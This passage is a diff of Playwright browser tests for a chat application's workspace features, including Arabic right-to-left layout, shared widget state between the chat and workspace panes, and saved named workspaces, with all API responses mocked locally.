@@ -857,6 +857,24 @@ test("V4 account appearance reads remote revision and updates through same-origi
   await expect(page.locator("html")).toHaveAttribute("data-v4-nav","bottom",{timeout:12000});
   await expect.poll(()=>page.evaluate(()=>document.documentElement.style.getPropertyValue("--v4-pref-accent"))).toBe("#438cf0");
   expect(updates).toHaveLength(1);
+  snapshot={revision:4,preferences:{...snapshot.preferences,locale:"ar"}};
+  const nav=page.getByRole("navigation",{name:"التنقل الرئيسي"});
+  await expect(nav).toHaveAttribute("dir","rtl",{timeout:12000});
+  await expect(nav.getByRole("button",{name:"المشاريع"})).toBeVisible();
+  const quick=page.getByRole("button",{name:/ابحث في أي موضوع/});
+  await expect(quick).toBeVisible();
+  let localizedRequest;
+  await page.route("**/dz/v2/personal/chat",r=>{localizedRequest=r.request().postDataJSON();return r.fulfill({json:{dispatch:"dragonzpyder_first_party",message:"Localized response"}});});
+  await quick.click();
+  await expect.poll(()=>localizedRequest?.message).toBe("ابحث معي في موضوع.");
+  await expect(page.getByText("Localized response",{exact:true})).toBeVisible();
+  await expect(page.locator("#message-input")).toHaveAttribute("dir","auto");
+  await page.getByRole("button",{name:"Toggle assistant panel",exact:true}).click();
+  const context=page.getByRole("complementary",{name:"لوحة المساعد"});
+  await expect(context).toHaveAttribute("dir","rtl");
+  await expect(context.getByRole("button",{name:"السياق",exact:true})).toBeVisible();
+  await context.getByRole("button",{name:"إغلاق لوحة المساعد",exact:true}).click();
+  await expect(context).toHaveCount(0);
 });
 
 test("V4 project folders use persisted owner-scoped API and keep chat available",async({page})=>{
@@ -2365,6 +2383,7 @@ test("research desk previews, rearranges, preserves edits, saves project and rel
  await work.getByRole("button",{name:"Use working table in chat"}).click();
  await expect(chat).toHaveValue(/Workspace selection for my next request[\s\S]*"Carbon","6"/);
  await chat.fill("Unsent research draft");
+ await controls.getByText("Customize layout",{exact:true}).click();
  const move=controls.getByRole("button",{name:"Move Work Area earlier"});
  await move.focus();await page.keyboard.press("Enter");
  await expect(cell).toHaveValue("6");
@@ -2419,6 +2438,7 @@ test("adaptive desk accepts optional registered panels and never auto-opens hist
  await expect(page.getByRole("region",{name:"Files",exact:true})).toContainText("No recorded conversation files");
  await expect(page.getByRole("region",{name:"Activity",exact:true})).toContainText("No execution receipt");
  await expect(page.getByRole("region",{name:"Work Area",exact:true})).not.toBeVisible();
+ await controls.getByText("Customize layout",{exact:true}).click();
  await controls.getByRole("button",{name:"Move Files earlier"}).click();
  await controls.getByRole("button",{name:"Cancel",exact:true}).click();
  await expect(controls).toHaveCount(0);
@@ -2609,6 +2629,7 @@ test("recorded MCP app result adapts once, loads actual SDK data, stages context
  await expect(page.getByText("Completed app read",{exact:true})).toBeVisible();
  await expect(controls).toHaveCount(0);expect(opens).toBe(1);
  await page.getByRole("button",{name:"Preview research desk"}).click();
+ await controls.getByText("Customize layout",{exact:true}).click();
  await controls.getByRole("combobox",{name:"Preview a workspace preset"}).selectOption("apps");
  await expect(result).toBeVisible();
  mismatch=true;await result.getByRole("button",{name:"Open result view"}).click();
@@ -2661,6 +2682,7 @@ test("separate Web sessions reconcile shared project revisions without overwriti
    if(await rebase.count())await rebase.click();
    await expect(c.getByRole("button",{name:"Save to this project"})).toBeEnabled();
   }
+  await cb.getByText("Customize layout",{exact:true}).click();
   await cb.getByRole("combobox",{name:"Preview a workspace preset"}).selectOption("development");
   await b.locator("#message-input").fill("Do not lose this draft");
   await ca.getByRole("button",{name:"Save to this project"}).click();
@@ -3037,6 +3059,12 @@ test("independent application panes share dataset and restore exact response lay
  await work.getByRole("spinbutton",{name:"January value"}).fill("30");
  await expect(total.getByLabel("Live values total")).toHaveText("63");
  await expect(chart.locator("polyline")).not.toHaveAttribute("points",before);
+ await page.getByRole("combobox",{name:"Focus workspace panel"}).selectOption("c_grid");
+ await expect(work.getByRole("spinbutton",{name:"January value"})).toHaveValue("30");
+ await expect(total).not.toBeVisible();
+ await page.getByRole("button",{name:"Restore all panels",exact:true}).click();
+ await expect(total.getByLabel("Live values total")).toHaveText("63");
+ expect(chatWrites).toBe(0);
  await work.getByRole("button",{name:"Save values"}).click();
  await expect(work.getByText(/Saved to this conversation/)).toBeVisible();
  await page.getByRole("button",{name:"Keep for this chat",exact:true}).click();
@@ -3053,6 +3081,348 @@ test("independent application panes share dataset and restore exact response lay
 });
 
 
+
+test("switch recorded applications and reopen original shared state by saved object identity",async({page})=>{
+ const cid="00000000-0000-4000-8000-000000000811",other="00000000-0000-4000-8000-000000000812",rid="00000000-0000-4000-8000-000000000813";
+ const proposal={"version":7,"type":"workspace_application","title":"Original application","layout":{"panels":[{"id":"chat","size":1},{"id":"c_original","size":3}]},"datasets":[{"id":"d_values","title":"Shared values","kind":"numeric","items":[{"label":"January","value":12},{"label":"February","value":18}]}],"components":[{"id":"c_original","title":"Original editor","dataset":"d_values","view":"grid"}]},reopened={"version":7,"type":"workspace_application","title":"Reopened application","layout":{"panels":[{"id":"chat","size":1},{"id":"c_alias","size":3}]},"datasets":[],"components":[{"id":"c_alias","title":"Reopened editor","widget":{"version":7,"type":"workspace_object","title":"Existing values","object_id":"00000000-0000-4000-8000-000000000829"}}]},rid2="00000000-0000-4000-8000-000000000814",objectId="00000000-0000-4000-8000-000000000829";
+ const raw=JSON.stringify({"version":7,"type":"workspace_sheet","title":"Shared values","items":[{"label":"January","value":12},{"label":"February","value":18}]}),digest=createHash("sha256").update(raw).digest("hex");
+ const fence=d=>["\x60\x60\x60dz-ui",JSON.stringify(d),"\x60\x60\x60"].join("\n");
+ await page.context().addCookies([{name:"__Host-dz_csrf",value:"test",secure:true,sameSite:"Lax",url:"https://127.0.0.1:5189"}]);
+ let writes=0,chatWrites=0;
+ let snapshot={revision:0,layout:null,previous_layout:null},widget={revision:1,values:["12","18"]},objectReads=0,legacyWrites=0;
+ await page.setViewportSize({width:1560,height:900});
+ await page.route("**/dz/status",r=>r.fulfill({json:{web_cutover_enabled:true}}));
+ await page.route("**/dz/v2/personal/status",r=>r.fulfill({json:{request_ledger_enabled:true,artifacts_enabled:true}}));
+ await page.route("**/dz/v2/personal/session",r=>r.fulfill({json:{authenticated:true,native_chat_enabled:true}}));
+ await page.route("**/dz/identity/v1/me",r=>r.fulfill({json:{id:"worksheet-owner",display_name:"Worksheet fixture"}}));
+ await page.route("**/dz/v2/personal/appearance",r=>{
+   if(r.request().method()!=="GET")writes++;
+   return r.fulfill({json:{revision:0,preferences:{workspacePreset:"auto"}}});
+ });
+ await page.route("**/dz/v2/personal/conversations",r=>r.fulfill({json:{conversations:[{id:cid,title:"Worksheet conversation"},{id:other,title:"Unrelated conversation"}]}}));
+ await page.route("**/dz/v2/personal/archive/conversations?*",r=>r.fulfill({json:{conversations:[],next_offset:null}}));
+ await page.route("**/dz/v2/personal/projects",r=>r.fulfill({json:{projects:[],conversation_layouts_enabled:true}}));
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/layout",r=>{
+   if(r.request().method()==="PATCH"){const body=r.request().postDataJSON();expect(body.expected_revision).toBe(snapshot.revision);chatWrites++;snapshot={revision:snapshot.revision+1,layout:body.layout,previous_layout:snapshot.layout};}
+   return r.fulfill({json:snapshot});
+ });
+ await page.route("**/dz/v2/personal/conversations/"+other+"/layout",r=>r.fulfill({json:{revision:0,layout:null,previous_layout:null}}));
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/widgets/"+rid+"/**",r=>{if(r.request().method()==="PATCH"){const body=r.request().postDataJSON();expect(body.expected_revision).toBe(widget.revision);expect(body.schema_json).toBe(raw);legacyWrites++;widget={revision:widget.revision+1,values:body.values};}return r.fulfill({json:widget});});
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/objects/"+objectId,r=>{objectReads++;return r.fulfill({json:{object_id:objectId,request_id:rid,path:"0.0",digest,schema_json:raw,...widget}});});
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/messages",r=>r.fulfill({json:{messages:[{role:"assistant",widget_request_id:rid,content:fence(proposal)},{role:"assistant",widget_request_id:rid2,content:fence(reopened)}]}}));
+ await page.route("**/dz/v2/personal/conversations/"+other+"/messages",r=>r.fulfill({json:{messages:[{role:"assistant",content:"Unrelated chat."}]}}));
+ await page.route("**/dz/v2/personal/workflows",r=>r.fulfill({json:{workflows:[]}}));
+ await page.route("**/dz/v2/personal/goals",r=>r.fulfill({json:{goals:[]}}));
+ await page.goto("/app");
+ await page.locator("#sidebar").getByRole("button",{name:"Worksheet conversation",exact:true}).click({timeout:8000});
+ const preview=page.getByRole("region",{name:"Original application",exact:true}).getByRole("button",{name:"Preview workspace layout"});
+ await preview.click({timeout:8000});
+ const original=page.getByRole("region",{name:"Original editor",exact:true});
+ await expect(original.getByRole("spinbutton",{name:"January value"})).toHaveValue("12");
+ await original.getByRole("spinbutton",{name:"January value"}).fill("30",{timeout:8000});
+ const switcher=page.getByRole("combobox",{name:"Switch workspace application"});
+ await switcher.selectOption(rid2+":0",{timeout:8000});
+ const alias=page.getByRole("region",{name:"Reopened editor",exact:true});
+ await expect(alias.getByRole("spinbutton",{name:"January value"})).toHaveValue("30");
+ expect(objectReads).toBeGreaterThan(0);
+ await alias.getByRole("button",{name:"Save values",exact:true}).click({timeout:8000});
+ await expect(alias.getByText("Saved to this conversation",{exact:true})).toBeVisible();
+ await switcher.selectOption(rid+":0",{timeout:8000});
+ await expect(original.getByRole("spinbutton",{name:"January value"})).toHaveValue("30");
+ expect(legacyWrites).toBe(1);expect(chatWrites).toBe(0);expect(writes).toBe(0);
+});
+
+test("legacy GenUI calculator opens in the adaptive workspace with one shared live value",async({page})=>{
+ const cid="00000000-0000-4000-8000-000000000811",other="00000000-0000-4000-8000-000000000812",rid="00000000-0000-4000-8000-000000000813";
+ const proposal={version:2,type:"calculator",title:"Legacy budget",operation:"product",inputs:[{label:"Units",initial:2},{label:"Price",initial:10}],resultLabel:"Total"};
+ const rid2="00000000-0000-4000-8000-000000000814",second={version:1,type:"checklist",title:"Review tasks",items:[{label:"Inspect inputs"},{label:"Check result"}]};
+ const fence=d=>["\x60\x60\x60dz-ui",JSON.stringify(d),"\x60\x60\x60"].join("\n");
+ await page.context().addCookies([{name:"__Host-dz_csrf",value:"test",secure:true,sameSite:"Lax",url:"https://127.0.0.1:5189"}]);
+ let writes=0,chatWrites=0;
+ let snapshot={revision:0,layout:null,previous_layout:null},widget={revision:1,values:["12","18"]},objectReads=0,legacyWrites=0;
+ await page.setViewportSize({width:1560,height:900});
+ await page.route("**/dz/status",r=>r.fulfill({json:{web_cutover_enabled:true}}));
+ await page.route("**/dz/v2/personal/status",r=>r.fulfill({json:{request_ledger_enabled:true,artifacts_enabled:true}}));
+ await page.route("**/dz/v2/personal/session",r=>r.fulfill({json:{authenticated:true,native_chat_enabled:true}}));
+ await page.route("**/dz/identity/v1/me",r=>r.fulfill({json:{id:"worksheet-owner",display_name:"Worksheet fixture"}}));
+ await page.route("**/dz/v2/personal/appearance",r=>{
+   if(r.request().method()!=="GET")writes++;
+   return r.fulfill({json:{revision:0,preferences:{workspacePreset:"auto"}}});
+ });
+ await page.route("**/dz/v2/personal/conversations",r=>r.fulfill({json:{conversations:[{id:cid,title:"Worksheet conversation"},{id:other,title:"Unrelated conversation"}]}}));
+ await page.route("**/dz/v2/personal/archive/conversations?*",r=>r.fulfill({json:{conversations:[],next_offset:null}}));
+ await page.route("**/dz/v2/personal/projects",r=>r.fulfill({json:{projects:[],conversation_layouts_enabled:true}}));
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/layout",r=>{
+   if(r.request().method()==="PATCH"){const body=r.request().postDataJSON();expect(body.expected_revision).toBe(snapshot.revision);chatWrites++;snapshot={revision:snapshot.revision+1,layout:body.layout,previous_layout:snapshot.layout};}
+   return r.fulfill({json:snapshot});
+ });
+ await page.route("**/dz/v2/personal/conversations/"+other+"/layout",r=>r.fulfill({json:{revision:0,layout:null,previous_layout:null}}));
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/messages",r=>r.fulfill({json:{messages:[{role:"assistant",widget_request_id:rid,content:fence(proposal)},{role:"assistant",widget_request_id:rid2,content:fence(second)}]}}));
+ await page.route("**/dz/v2/personal/conversations/"+other+"/messages",r=>r.fulfill({json:{messages:[{role:"assistant",content:"Unrelated chat."}]}}));
+ await page.route("**/dz/v2/personal/workflows",r=>r.fulfill({json:{workflows:[]}}));
+ await page.route("**/dz/v2/personal/goals",r=>r.fulfill({json:{goals:[]}}));
+ await page.goto("/app");
+ await page.locator("#sidebar").getByRole("button",{name:"Worksheet conversation",exact:true}).click();
+ const inline=page.locator(".v4-generated-ui[aria-label=\"Legacy budget\"]").filter({has:page.getByRole("button",{name:"Open in workspace",exact:true})});
+ await expect(inline.getByRole("spinbutton",{name:"Units"})).toHaveValue("2");
+ await inline.getByRole("spinbutton",{name:"Units"}).fill("5");
+ await inline.getByRole("button",{name:"Open in workspace",exact:true}).click();
+ const pane=page.locator(".dz-application-pane").filter({has:page.getByRole("spinbutton",{name:"Units"})});
+ await expect(pane.getByRole("spinbutton",{name:"Units"})).toHaveValue("5");
+ await pane.getByRole("spinbutton",{name:"Price"}).fill("20");
+ await expect(inline.getByRole("spinbutton",{name:"Price"})).toHaveValue("20");
+ await expect(pane.locator("output")).toHaveText("100");
+ await page.getByText("Customize layout",{exact:true}).click();
+ await page.getByRole("combobox",{name:"Add recorded application"}).selectOption(rid2+":0");
+ const tasks=page.locator(".dz-application-pane").filter({has:page.getByRole("checkbox",{name:"Inspect inputs"})});
+ await expect(tasks.getByRole("checkbox",{name:"Inspect inputs"})).toBeVisible();
+ await tasks.getByRole("checkbox",{name:"Inspect inputs"}).check();
+ await expect(page.locator(".v4-generated-ui[aria-label=\"Review tasks\"]").filter({has:page.getByRole("button",{name:"Open in workspace",exact:true})}).getByRole("checkbox",{name:"Inspect inputs"})).toBeChecked();
+ await expect(pane.locator("output")).toHaveText("100");
+ await page.getByRole("button",{name:"Keep for this chat",exact:true}).click();
+ await expect.poll(()=>snapshot.layout?.bindings?.length).toBe(2);
+ await page.reload();
+ await page.locator("#sidebar").getByRole("button",{name:"Worksheet conversation",exact:true}).click();
+ await expect(page.locator(".dz-application-pane").filter({has:page.getByRole("checkbox",{name:"Inspect inputs"})})).toBeVisible();
+ expect(chatWrites).toBe(1);expect(writes).toBe(0);
+});
+
+test("named workspace lifecycle reopens the source conversation without duplicating data",async({page})=>{
+ const cid="00000000-0000-4000-8000-000000000811",other="00000000-0000-4000-8000-000000000812",rid="00000000-0000-4000-8000-000000000813";
+ const proposal={version:2,type:"calculator",title:"Legacy budget",operation:"product",inputs:[{label:"Units",initial:2},{label:"Price",initial:10}],resultLabel:"Total"};
+ const rid2="00000000-0000-4000-8000-000000000814",second={version:1,type:"checklist",title:"Review tasks",items:[{label:"Inspect inputs"},{label:"Check result"}]};
+ const fence=d=>["\x60\x60\x60dz-ui",JSON.stringify(d),"\x60\x60\x60"].join("\n");
+ await page.context().addCookies([{name:"__Host-dz_csrf",value:"test",secure:true,sameSite:"Lax",url:"https://127.0.0.1:5189"}]);
+ let writes=0,chatWrites=0;
+ let snapshot={revision:0,layout:null,previous_layout:null},widget={revision:1,values:["12","18"]},objectReads=0,legacyWrites=0;
+ await page.setViewportSize({width:1560,height:900});
+ await page.route("**/dz/status",r=>r.fulfill({json:{web_cutover_enabled:true}}));
+ await page.route("**/dz/v2/personal/status",r=>r.fulfill({json:{request_ledger_enabled:true,artifacts_enabled:true,named_workspaces_enabled:true}}));
+ await page.route("**/dz/v2/personal/session",r=>r.fulfill({json:{authenticated:true,native_chat_enabled:true}}));
+ await page.route("**/dz/identity/v1/me",r=>r.fulfill({json:{id:"worksheet-owner",display_name:"Worksheet fixture"}}));
+ await page.route("**/dz/v2/personal/appearance",r=>{
+   if(r.request().method()!=="GET")writes++;
+   return r.fulfill({json:{revision:0,preferences:{workspacePreset:"auto"}}});
+ });
+ await page.route("**/dz/v2/personal/conversations",r=>r.fulfill({json:{conversations:[{id:cid,title:"Worksheet conversation"},{id:other,title:"Unrelated conversation"}]}}));
+ await page.route("**/dz/v2/personal/archive/conversations?*",r=>r.fulfill({json:{conversations:[],next_offset:null}}));
+ await page.route("**/dz/v2/personal/projects",r=>r.fulfill({json:{projects:[],conversation_layouts_enabled:true}}));
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/layout",r=>{
+   if(r.request().method()==="PATCH"){const body=r.request().postDataJSON();expect(body.expected_revision).toBe(snapshot.revision);chatWrites++;snapshot={revision:snapshot.revision+1,layout:body.layout,previous_layout:snapshot.layout};}
+   return r.fulfill({json:snapshot});
+ });
+ await page.route("**/dz/v2/personal/conversations/"+other+"/layout",r=>r.fulfill({json:{revision:0,layout:null,previous_layout:null}}));
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/messages",r=>r.fulfill({json:{messages:[{role:"assistant",widget_request_id:rid,content:fence(proposal)},{role:"assistant",widget_request_id:rid2,content:fence(second)}]}}));
+ await page.route("**/dz/v2/personal/conversations/"+other+"/messages",r=>r.fulfill({json:{messages:[{role:"assistant",content:"Unrelated chat."}]}}));
+ await page.route("**/dz/v2/personal/workflows",r=>r.fulfill({json:{workflows:[]}}));
+ await page.route("**/dz/v2/personal/goals",r=>r.fulfill({json:{goals:[]}}));
+ let inventory=[],created=0,deleted=0;
+ await page.route("**/dz/v2/personal/workspaces",r=>{
+   if(r.request().method()==="POST"){const b=r.request().postDataJSON();expect(b.conversation_id).toBe(cid);inventory=[{...b,revision:1}];created++;return r.fulfill({json:inventory[0]});}
+   return r.fulfill({json:{workspaces:inventory}});
+ });
+ await page.route("**/dz/v2/personal/workspaces/*",r=>{
+   const old=inventory[0];
+   if(r.request().method()==="DELETE"){expect(new URL(r.request().url()).searchParams.get("expected_revision")).toBe(String(old.revision));inventory=[];deleted++;return r.fulfill({json:{removed:true,id:old.id}});}
+   const b=r.request().postDataJSON();expect(b.expected_revision).toBe(old.revision);inventory=[{...old,...(b.layout?{layout:b.layout}:{}),name:b.name,revision:old.revision+1}];return r.fulfill({json:inventory[0]});
+ });
+ await page.goto("/app");
+ await page.locator("#sidebar").getByRole("button",{name:"Worksheet conversation",exact:true}).click();
+ const inline=page.locator(".v4-generated-ui[aria-label=\"Legacy budget\"]").filter({has:page.getByRole("button",{name:"Open in workspace",exact:true})});
+ await inline.getByRole("button",{name:"Open in workspace",exact:true}).click();
+ await page.getByText("Saved workspaces",{exact:true}).click();
+ const library=page.locator("#sidebar").locator("details").filter({has:page.getByText("Saved workspaces",{exact:true})});
+ await library.getByLabel("Workspace name").fill("Budget workspace");
+ await library.getByRole("button",{name:"Save current workspace",exact:true}).click();
+ await expect(library.getByRole("button",{name:"Budget workspace",exact:true})).toBeVisible();
+ expect(created).toBe(1);expect(inventory[0].layout.application.request_id).toBe(rid);
+ page.once("dialog",d=>d.accept("Renamed budget"));
+ await library.getByRole("button",{name:"Rename Budget workspace"}).click();
+ await expect(library.getByRole("button",{name:"Renamed budget",exact:true})).toBeVisible();
+ await page.reload();
+ await page.locator("#sidebar").getByRole("button",{name:"Unrelated conversation",exact:true}).click();
+ await page.getByText("Saved workspaces",{exact:true}).click();
+ await library.getByRole("button",{name:"Renamed budget",exact:true}).click();
+ await expect(page.locator(".dz-application-pane").filter({has:page.getByRole("spinbutton",{name:"Units"})})).toBeVisible();
+ await expect(page.getByRole("button",{name:"Keep for this chat",exact:true})).toBeVisible();
+ page.once("dialog",d=>d.accept());
+ await library.getByRole("button",{name:"Remove Renamed budget"}).click();
+ await expect(library.getByText("No named workspaces yet.")).toBeVisible();
+ expect(created).toBe(1);expect(deleted).toBe(1);expect(chatWrites).toBe(0);expect(writes).toBe(0);
+});
+
+
+test("legacy tab selection and grid filters stay synchronized between chat and workspace",async({page})=>{
+ const cid="00000000-0000-4000-8000-000000000811",other="00000000-0000-4000-8000-000000000812",rid="00000000-0000-4000-8000-000000000813";
+ const grid={version:7,type:"data_grid",title:"Records",columns:["Item","Value"],rows:[["Gamma",30],["Alpha",10],["Beta",20]]};
+ const proposal={version:7,type:"tabs",title:"Research view",tabs:[{label:"Table",child:grid},{label:"Notes",child:{version:7,type:"form",title:"Notes",fields:[{label:"Working note",type:"text",initial:""}]}}]};
+ const fence=d=>["\x60\x60\x60dz-ui",JSON.stringify(d),"\x60\x60\x60"].join("\n");
+ await page.context().addCookies([{name:"__Host-dz_csrf",value:"test",secure:true,sameSite:"Lax",url:"https://127.0.0.1:5189"}]);
+ let writes=0,chatWrites=0;
+ let snapshot={revision:0,layout:null,previous_layout:null},widget={revision:1,values:["12","18"]},objectReads=0,legacyWrites=0;
+ await page.setViewportSize({width:1560,height:900});
+ await page.route("**/dz/status",r=>r.fulfill({json:{web_cutover_enabled:true}}));
+ await page.route("**/dz/v2/personal/status",r=>r.fulfill({json:{request_ledger_enabled:true,artifacts_enabled:true}}));
+ await page.route("**/dz/v2/personal/session",r=>r.fulfill({json:{authenticated:true,native_chat_enabled:true}}));
+ await page.route("**/dz/identity/v1/me",r=>r.fulfill({json:{id:"worksheet-owner",display_name:"Worksheet fixture"}}));
+ await page.route("**/dz/v2/personal/appearance",r=>{
+   if(r.request().method()!=="GET")writes++;
+   return r.fulfill({json:{revision:0,preferences:{workspacePreset:"auto"}}});
+ });
+ await page.route("**/dz/v2/personal/conversations",r=>r.fulfill({json:{conversations:[{id:cid,title:"Worksheet conversation"},{id:other,title:"Unrelated conversation"}]}}));
+ await page.route("**/dz/v2/personal/archive/conversations?*",r=>r.fulfill({json:{conversations:[],next_offset:null}}));
+ await page.route("**/dz/v2/personal/projects",r=>r.fulfill({json:{projects:[],conversation_layouts_enabled:true}}));
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/layout",r=>{
+   if(r.request().method()==="PATCH"){const body=r.request().postDataJSON();expect(body.expected_revision).toBe(snapshot.revision);chatWrites++;snapshot={revision:snapshot.revision+1,layout:body.layout,previous_layout:snapshot.layout};}
+   return r.fulfill({json:snapshot});
+ });
+ await page.route("**/dz/v2/personal/conversations/"+other+"/layout",r=>r.fulfill({json:{revision:0,layout:null,previous_layout:null}}));
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/messages",r=>r.fulfill({json:{messages:[{role:"assistant",widget_request_id:rid,content:fence(proposal)}]}}));
+ await page.route("**/dz/v2/personal/conversations/"+other+"/messages",r=>r.fulfill({json:{messages:[{role:"assistant",content:"Unrelated chat."}]}}));
+ await page.route("**/dz/v2/personal/workflows",r=>r.fulfill({json:{workflows:[]}}));
+ await page.route("**/dz/v2/personal/goals",r=>r.fulfill({json:{goals:[]}}));
+ await page.goto("/app");
+ await page.locator("#sidebar").getByRole("button",{name:"Worksheet conversation",exact:true}).click();
+ const inline=page.locator(".v4-generated-ui[aria-label=\"Research view\"]").filter({has:page.getByRole("button",{name:"Open in workspace",exact:true})});
+ await inline.getByRole("searchbox",{name:"Filter rows"}).fill("beta");
+ await inline.getByRole("button",{name:"Value",exact:true}).click();
+ await inline.getByRole("button",{name:"Open in workspace",exact:true}).click();
+ const pane=page.locator(".dz-application-pane").filter({has:page.getByRole("tab",{name:"Table",exact:true})});
+ await expect(pane.getByRole("searchbox",{name:"Filter rows"})).toHaveValue("beta");
+ await expect(pane.getByRole("columnheader",{name:/Value/})).toHaveAttribute("aria-sort","ascending");
+ await expect(pane.getByRole("status")).toHaveText("1 of 3 rows");
+ await pane.getByRole("button",{name:"Reset table"}).click();
+ await expect(inline.getByRole("searchbox",{name:"Filter rows"})).toHaveValue("");
+ await expect(inline.getByRole("columnheader",{name:/Value/})).toHaveAttribute("aria-sort","none");
+ await pane.getByRole("tab",{name:"Notes",exact:true}).click();
+ await expect(inline.getByRole("tab",{name:"Notes",exact:true})).toHaveAttribute("aria-selected","true");
+ await pane.getByRole("textbox",{name:"Working note"}).fill("Local draft");
+ await expect(inline.getByRole("textbox",{name:"Working note"})).toHaveValue("Local draft");
+ await expect(inline.getByRole("button",{name:"Remember values for this session"})).toHaveCount(0);
+ await inline.getByRole("tab",{name:"Table",exact:true}).click();
+ await expect(pane.getByRole("tab",{name:"Table",exact:true})).toHaveAttribute("aria-selected","true");
+ await pane.getByRole("searchbox",{name:"Filter rows"}).fill("alpha");
+ await pane.getByRole("tab",{name:"Notes",exact:true}).click();
+ await expect(inline.getByRole("textbox",{name:"Working note"})).toHaveValue("Local draft");
+ await inline.getByRole("tab",{name:"Table",exact:true}).click();
+ await expect(pane.getByRole("searchbox",{name:"Filter rows"})).toHaveValue("alpha");
+ expect(writes).toBe(0);expect(chatWrites).toBe(0);expect(legacyWrites).toBe(0);
+});
+
+test("Scientific and chart GenUI compose with shared controls and one animation clock",async({page})=>{
+ const cid="00000000-0000-4000-8000-000000000951",rid="00000000-0000-4000-8000-000000000952",rid2="00000000-0000-4000-8000-000000000953";
+ const science={version:7,type:"scientific_view",title:"Shared simulation",columns:1,controls:[{id:"t",label:"Time",min:0,max:100,step:1,initial:1,unit:"s"}],panels:[{kind:"value",title:"Elapsed",expr:"t",unit:"s"}]};
+ const chart={version:7,type:"chart",title:"Shared chart",kind:"bar",xLabel:"Group",yLabel:"Units",series:[{label:"Actual",points:[{x:"A",y:4}]},{label:"Plan",points:[{x:"A",y:5}]}]};
+ const fence=d=>["\x60\x60\x60dz-ui",JSON.stringify(d),"\x60\x60\x60"].join("\n");
+ let saved={revision:0,values:null},writes=0;
+ await page.context().addCookies([{name:"__Host-dz_csrf",value:"test",secure:true,sameSite:"Lax",url:"https://127.0.0.1:5189"}]);
+ await page.setViewportSize({width:1560,height:900});
+ await page.route("**/dz/status",r=>r.fulfill({json:{web_cutover_enabled:true}}));
+ await page.route("**/dz/v2/personal/status",r=>r.fulfill({json:{request_ledger_enabled:true,artifacts_enabled:true}}));
+ await page.route("**/dz/v2/personal/session",r=>r.fulfill({json:{authenticated:true,native_chat_enabled:true}}));
+ await page.route("**/dz/identity/v1/me",r=>r.fulfill({json:{id:"science-owner",display_name:"Science fixture"}}));
+ await page.route("**/dz/v2/personal/appearance",r=>r.fulfill({json:{revision:0,preferences:{workspacePreset:"auto"}}}));
+ await page.route("**/dz/v2/personal/conversations",r=>r.fulfill({json:{conversations:[{id:cid,title:"Shared science fixture"}]}}));
+ await page.route("**/dz/v2/personal/archive/conversations?*",r=>r.fulfill({json:{conversations:[],next_offset:null}}));
+ await page.route("**/dz/v2/personal/projects",r=>r.fulfill({json:{projects:[],conversation_layouts_enabled:true}}));
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/layout",r=>r.fulfill({json:{revision:0,layout:null,previous_layout:null}}));
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/messages",r=>r.fulfill({json:{messages:[{role:"assistant",widget_request_id:rid,content:fence(science)},{role:"assistant",widget_request_id:rid2,content:fence(chart)}]}}));
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/widgets/"+rid+"/**",r=>{if(r.request().method()==="PATCH"){const body=r.request().postDataJSON();expect(body.expected_revision).toBe(saved.revision);writes++;saved={revision:saved.revision+1,values:body.values};}return r.fulfill({json:saved});});
+ await page.route("**/dz/v2/personal/workflows",r=>r.fulfill({json:{workflows:[]}}));
+ await page.route("**/dz/v2/personal/goals",r=>r.fulfill({json:{goals:[]}}));
+ await page.goto("/app");
+ await page.locator("#sidebar").getByRole("button",{name:"Shared science fixture",exact:true}).click();
+ const inline=page.locator(".v4-generated-ui[aria-label=\"Shared simulation\"]").filter({has:page.getByRole("button",{name:"Open in workspace",exact:true})});
+ await inline.getByRole("slider",{name:"Time",exact:true}).fill("5");
+ await inline.getByRole("button",{name:"Open in workspace",exact:true}).click();
+ const pane=page.locator(".dz-application-pane").filter({has:page.getByRole("slider",{name:"Time",exact:true})});
+ await expect(pane.getByRole("slider",{name:"Time",exact:true})).toHaveValue("5");
+ await pane.getByRole("button",{name:"Play animation",exact:true}).click();
+ await expect(inline.getByRole("button",{name:"Pause animation",exact:true})).toBeVisible();
+ await expect(inline.getByRole("button",{name:"Save parameters",exact:true})).toBeDisabled();
+ await inline.getByRole("button",{name:"Pause animation",exact:true}).click();
+ await expect(pane.getByRole("button",{name:"Play animation",exact:true})).toBeVisible();
+ await pane.getByRole("slider",{name:"Time",exact:true}).fill("12");
+ await expect(inline.getByRole("slider",{name:"Time",exact:true})).toHaveValue("12");
+ await expect(inline.locator("output")).toHaveText("12 s");
+ await pane.getByRole("button",{name:"Save parameters",exact:true}).click();
+ await expect(inline.getByText(/Saved to this conversation/)).toBeVisible();
+ expect(saved.values).toEqual(["12"]);expect(writes).toBe(1);
+ await page.getByText("Customize layout",{exact:true}).click();
+ await page.getByRole("combobox",{name:"Add recorded application"}).selectOption(rid2+":0");
+ const chartPane=page.locator(".dz-application-pane").filter({has:page.getByRole("combobox",{name:"Inspect chart point"})});
+ const chartInline=page.locator(".v4-generated-ui[aria-label=\"Shared chart\"]").filter({has:page.getByRole("button",{name:"Open in workspace",exact:true})});
+ await chartPane.getByRole("button",{name:/Actual/}).click();
+ await expect(chartInline.getByRole("button",{name:/Actual/})).toHaveAttribute("aria-pressed","false");
+ await chartInline.getByRole("combobox",{name:"Inspect chart point"}).selectOption("1:0");
+ await expect(chartPane.getByRole("status")).toContainText("Plan");
+ expect(writes).toBe(1);
+});
+
+test("semantic matrix and analysis share edits, sorting, undo and initial save",async({page})=>{
+ const cid="00000000-0000-4000-8000-000000000811",other="00000000-0000-4000-8000-000000000812",rid="00000000-0000-4000-8000-000000000813";
